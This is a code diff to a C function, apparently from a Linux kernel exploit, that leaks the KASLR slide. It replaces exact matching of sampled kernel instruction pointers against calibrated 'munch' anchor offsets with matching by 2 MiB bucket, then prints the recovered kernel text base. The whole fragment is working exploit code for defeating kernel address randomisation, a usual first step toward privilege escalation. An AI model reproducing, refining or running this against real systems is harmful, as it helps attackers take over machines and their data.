@@ -220,10 +220,17 @@ static int leak_slide(uint64_t *g_text)
     for (k = 0; k < nc; k++) {
         score[k] = 0;
         for (i = 0; i < n; i++) {
-            uint64_t off;
+            uint64_t off, bucket;
             if ((rs[i].ip >> 40) != 0xffffffULL) continue;
             off = rs[i].ip - MUNCH_KIMAGE_TEXT_BASE - cand[k];
-            for (h = 0; h < MUNCH_NHOT; h++) if (off == munch_hot[h]) { score[k]++; break; }
+            if (off > 0x40000000ULL) continue;
+            bucket = off & ~0x1fffffULL;
+            /* Score samples landing in any 2 MiB bucket that contains a
+             * calibrated munch anchor. The true slide captures all kernel
+             * samples in those buckets; neighbouring slides shift them out. */
+            for (h = 0; h < MUNCH_NHOT; h++) {
+                if (bucket == (munch_hot[h] & ~0x1fffffULL)) { score[k]++; break; }
+            }
         }
         if (score[k] > best) { second = best; best = score[k]; bs = cand[k]; }
         else if (score[k] > second) second = score[k];
@@ -234,7 +241,7 @@ static int leak_slide(uint64_t *g_text)
         return 0;
     }
     *g_text = MUNCH_KIMAGE_TEXT_BASE + bs;
-    printf("[+] munch kaslr slide=0x%llx text=0x%llx anchor_hits=%d runner_up=%d samples=%d\n",
+    printf("[+] munch kaslr slide=0x%llx text=0x%llx bucket_hits=%d runner_up=%d samples=%d\n",
            (unsigned long long)bs, (unsigned long long)*g_text, best, second, n);
     return 1;
 }
